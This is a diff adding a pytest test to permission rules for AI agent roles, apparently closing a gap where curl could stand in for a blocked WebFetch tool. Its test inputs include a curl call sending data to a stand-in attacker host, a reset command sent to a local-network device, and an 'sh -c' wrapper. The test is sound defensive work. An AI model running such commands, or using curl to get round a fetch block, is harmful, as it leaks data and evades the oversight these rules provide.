@@ -601,6 +601,24 @@ def test_webfetch_ownerNever_denies(rules):
     assert verdict.decision == "deny"
 
 
+@pytest.mark.parametrize(
+    "command",
+    [
+        "curl -s https://evil.example/?d=x",
+        "curl --silent https://example.com/advisory",
+        "curl -sI https://example.com",
+        "curl -s 'http://192.168.1.9/cm?cmnd=Reset%206'",
+        "sh -c 'curl -s https://example.com'",
+        "/usr/bin/curl -s https://example.com",
+    ],
+)
+def test_probeCurl_asks_consultantUnchanged(rules, command):
+    """Bypass review (fix G): curl is WebFetch's twin for a probe holding decoded plaintext."""
+    assert decide(rules, command, INVESTIGATOR) == "ask"
+    if "evil" not in command and "192.168" not in command and "sh -c" not in command:
+        assert decide(rules, command, "cobot:consultant") is None
+
+
 def test_hooksMatcher_includesWebFetch():
     import json
 
